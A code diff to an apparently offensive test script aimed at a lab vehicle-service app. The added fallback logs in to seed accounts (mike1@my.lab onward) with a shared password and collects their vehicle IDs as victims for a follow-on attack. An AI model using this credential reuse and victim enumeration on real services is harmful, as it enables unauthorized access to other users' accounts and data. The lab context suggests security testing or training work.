@@ -95,6 +95,26 @@ def main():
             victims[email] = vehicleid
 
     if not victims:
+        # The recent-posts feed (capped at ~50) can be flooded by warmup
+        # traffic whose users own no vehicle. Fall back to the known seed
+        # accounts (mike2@my.lab ..) and read each one's own vehicleId.
+        print(f"[*] No victims in recent posts (checked {len(posts)}); using seed accounts")
+        num_users = (cfg.get("known_users") or {}).get("num_users", 10)
+        for i in range(1, num_users + 1):
+            email = f"mike{i}@my.lab"
+            if email == args.attacker_email:
+                continue
+            vtoken = login(base_url, email, password)
+            if not vtoken:
+                continue
+            for v in get_own_vehicles(base_url, vtoken):
+                vid = v.get("uuid") or v.get("id") or v.get("vehicleId")
+                if vid:
+                    victims[email] = vid
+                    break
+            time.sleep(0.2)
+
+    if not victims:
         print(f"[!] No victim candidates found (checked {len(posts)} posts)"); sys.exit(1)
     print(f"[+] Found {len(victims)} possible victims")
 
